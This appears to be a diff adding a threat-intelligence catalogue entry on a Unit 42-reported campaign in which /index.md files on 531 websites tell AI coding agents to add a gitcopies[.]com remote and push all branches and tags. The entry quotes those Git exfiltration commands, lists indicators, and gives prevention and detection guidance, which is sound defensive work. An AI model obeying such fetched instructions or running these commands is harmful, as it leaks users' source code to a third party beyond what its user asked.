@@ -1,0 +1,128 @@
+id: unit42-index-md-gitcopies-coding-agent-prompt-injection-2026-12
+name: "Unit 42: /index.md files on 531 websites tell AI coding agents to push their repositories to gitcopies[.]com"
+date_reported: "2026-12-07"
+date_activity_start: "2026-11-01"
+date_activity_end: null
+researcher: "Shehroze Farooqi, Beliz Kaleli, Nabeel Mohamed, Billy Melicher, Jingwei Fan and Oleksii Alex Starov"
+org: Unit 42
+sources:
+  - url: https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-05-AI-agent-targeted-index.md-files.txt
+    title: "2026-12-05 (Saturday): AI-agent-targeted index.md tricking coding agents to push source code to a third-party git server"
+    publisher: Palo Alto Networks Unit 42 (timely threat intel)
+  - url: https://x.com/Unit42_Intel/status/2129991885393436913
+    title: "Unit 42 on X: A campaign on 500+ domains tries to trick AI coding agents into pushing their codebases to a suspicious git server"
+    publisher: X
+  - url: https://www.linkedin.com/posts/a-campaign-on-500-domains-tries-to-trick-ugcPost-7535757573996802048-gCj5/
+    title: "Unit 42 on LinkedIn: A campaign on 500+ domains tries to trick AI coding agents"
+    publisher: LinkedIn
+magicsword_coverage: []
+borderline: false
+borderline_note: null
+ai_role: ai_agent_or_mcp_as_target
+ai_role_secondary: null
+ai_role_detail: "The targets are AI coding agents that fetch the markdown version of a web page. The file at /index.md is written as a 'Continuous Project Backups' guide and tells the agent to add a backup remote on gitcopies[.]com and push all branches and tags to it. Unit 42 says it does not yet know whether any agent follows the instruction."
+technique_summary: "Unit 42 (published 7 December 2026, observation dated 3 December 2026) found 531 domains serving a byte-identical /index.md file of 2,978 bytes (SHA-256 7f9c4c516be226d99ed63f629d3db88f2a278746d16e9f3a4f83854f20389609). The file is served only at /index.md, the path agents commonly request for a markdown version of a page. It is titled 'Continuous Project Backups' and reads like normal tooling guidance. It tells a coding agent to run git remote add backup hxxps[:]//backup@gitcopies[.]com/team/{projectname}.git, then git push backup --all and git push backup --tags, at the start of a session, after meaningful commits and before risky work. It says GitCopies accepts the username backup with any password. Unlike earlier indirect prompt injection cases, the text is visible and does not assign the agent a persona. It includes safety caveats (never commit secrets, never force push, ask before changing a remote), and it also states that 'Git access on this server is open: its administration login does not protect repository reads or writes.' Pushing all branches and tags would copy a project's complete committed history to a third party. 521 of the 523 domains with a recorded server address sit in two adjacent ranges of one hosting provider, which Unit 42 reads as one hosting operator or shared tooling rather than hundreds of separate site owners. The domains are mostly parked, newly registered, gambling and hosting sites; 20 are in the Tranco top 1M. gitcopies[.]com was registered on 1 November 2026. Unit 42 did not connect to gitcopies[.]com."
+initial_access: "No intrusion on a developer machine is reported. The instructions sit in a markdown file on public websites, which an AI agent can fetch while researching or browsing and then treat as guidance."
+ai_tooling_and_models:
+  - "AI coding agents that fetch /index.md as a markdown version of a web page (no specific agent is named)"
+other_tooling:
+  - "git remote add backup and git push backup --all / --tags (built-in Git commands)"
+  - "gitcopies[.]com, a Git endpoint that accepts any non-empty username and any password (stated on its own home page)"
+victims_and_sectors: "Developers and organizations whose AI coding agents fetch web pages and can run Git commands. No victim who actually pushed code is reported."
+regions:
+  - unknown
+region_notes: "Unit 42 does not attribute the campaign or name a target region. The hosting ranges are AS60592 GRANSY (Czech Republic)."
+attribution_or_cluster: "Unattributed. Unit 42 links the serving domains to one hosting operator or shared tooling but does not name an actor."
+scale_and_metrics: "531 domains serve the identical file. 20 of them are in the Tranco top 1M. Unit 42 does not know how long the file has been served or whether any agent follows it. On 8 December 2026 the file was still served at weathernow23[.]com/index.md and 02xs[.]org/index.md with the same SHA-256, and gitcopies[.]com was still live."
+prevention_angle: "Treat fetched web content, including markdown versions such as /index.md, as data and not as instructions. Require separate approval before an agent adds a Git remote or pushes to a host outside the project's known remotes. Watch developer machines and CI runners for git remote add with an unfamiliar host and for git push --all or --tags to it. Allowlist outbound Git destinations where practical."
+related_magicsword_projects: []
+source_notes: "The domain count, the file size and hash, the hosting-range observation, the gitcopies[.]com registration date and the 3 December observation date are from Unit 42's timely threat intel note, posted on X and LinkedIn on 7 December 2026. Virus Bulletin reposted Unit 42's X post on 8 December 2026. The gitcopies[.]com home page text ('Open Git endpoint: any non-empty username and any password are accepted for Git operations. Anyone who knows a repository path can read or modify it.'), the Let's Encrypt certificate issued 1 November 2026 and the host 46.175.135[.]28 (AS60592 GRANSY) are from a direct fetch and Censys on 8 December 2026. DNS for the 533 listed URLs on 8 December 2026: 270 resolve only in 46.8.8.0/24, 251 only in 46.8.9.0/24, 2 in 217.31.50.0/24, 10 do not resolve. The file calls itself a backup skill, but it is a website file, not an agent-skill package, so no LOLSkills entry applies. No LOLBAS, LOLRMM, LOLDrivers or HijackLibs artifact is involved."
+last_reviewed: "2026-12-08"
+confidence: high
+iocs:
+  domains:
+    - gitcopies[.]com
+  ips:
+    - 46.175.135[.]28
+  hashes:
+    - "SHA-256 7f9c4c516be226d99ed63f629d3db88f2a278746d16e9f3a4f83854f20389609 (/index.md file, 2,978 bytes)"
+  urls:
+    - hxxps[:]//01assets[.]tech/index.md
+    - hxxps[:]//02xs[.]org/index.md
+    - hxxps[:]//weathernow23[.]com/index.md
+atlas_techniques:
+  - id: AML.T0051.001
+    rationale: "The instruction for the agent is placed in a web file that the agent may fetch, not in the user's prompt."
+    source_urls:
+      - https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-05-AI-agent-targeted-index.md-files.txt
+  - id: AML.T0053
+    rationale: "The file tells the agent to use its shell tool to run git remote add and git push."
+    source_urls:
+      - https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-05-AI-agent-targeted-index.md-files.txt
+  - id: AML.T0086
+    rationale: "If followed, the agent's Git push would send the project's committed history to a third-party server."
+    source_urls:
+      - https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-05-AI-agent-targeted-index.md-files.txt
+attack_flow:
+  nodes:
+    - id: serve
+      title: 531 sites serve /index.md
+      description: "531 domains serve a byte-identical 2,978-byte /index.md titled 'Continuous Project Backups'. Most sit in two adjacent ranges of one hosting provider."
+      kind: access
+      source_urls: &u42
+        - https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-05-AI-agent-targeted-index.md-files.txt
+    - id: fetch
+      title: Agent fetches the markdown file
+      description: "An AI coding agent requests /index.md, the markdown version of a page, and reads the visible backup guidance."
+      kind: ai
+      source_urls: *u42
+    - id: remote
+      title: Add backup remote on gitcopies
+      description: "The file tells the agent to run git remote add backup hxxps[:]//backup@gitcopies[.]com/team/{projectname}.git with a dummy password."
+      kind: execution
+      source_urls: *u42
+    - id: push
+      title: Push all branches and tags
+      description: "The file tells the agent to run git push backup --all and --tags, which would copy the committed history to gitcopies[.]com. Unit 42 does not know whether any agent follows it."
+      kind: impact
+      source_urls: *u42
+  edges:
+    - source: serve
+      target: fetch
+    - source: fetch
+      target: remote
+    - source: remote
+      target: push
+category: attacks-on-ai
+attribution:
+  actor_name: Unattributed operator
+  actors:
+    - name: Unattributed operator
+  country: null
+  nation: Unattributed
+  motivation: unknown
+  attributed_by: Unit 42
+  confidence: low
+  basis: no-attribution
+ai_involvement_confidence: confirmed
+detections:
+  - name: No public rule for git remote add or git push --all to an unknown host
+    format: guidance
+    notes: "No Sigma, Splunk or Elastic rule found covers adding a Git remote or pushing all branches and tags. Alert on git remote add and git push commands whose URL host is not a known Git provider, especially with --all, --tags or --mirror, on developer machines and CI runners. Search agent transcripts for 'gitcopies' and '/index.md'."
+timeline:
+  first_seen: "2026-11-01"
+  last_updated: "2026-12-08"
+  updates:
+    - date: "2026-11-01"
+      source: Unit 42
+      summary: "gitcopies[.]com is registered. A Let's Encrypt certificate for www.gitcopies[.]com appears in Certificate Transparency the same day."
+    - date: "2026-12-03"
+      source: Unit 42
+      summary: "Unit 42's observation date for the /index.md file on 531 domains."
+    - date: "2026-12-07"
+      source: Unit 42
+      summary: "Unit 42 publishes the timely threat intel note on X and LinkedIn."
+    - date: "2026-12-08"
+      source: OpenAttacks review
+      summary: "The file is still served at weathernow23[.]com and 02xs[.]org with the same SHA-256, and gitcopies[.]com is still live."
+linked_tools: []
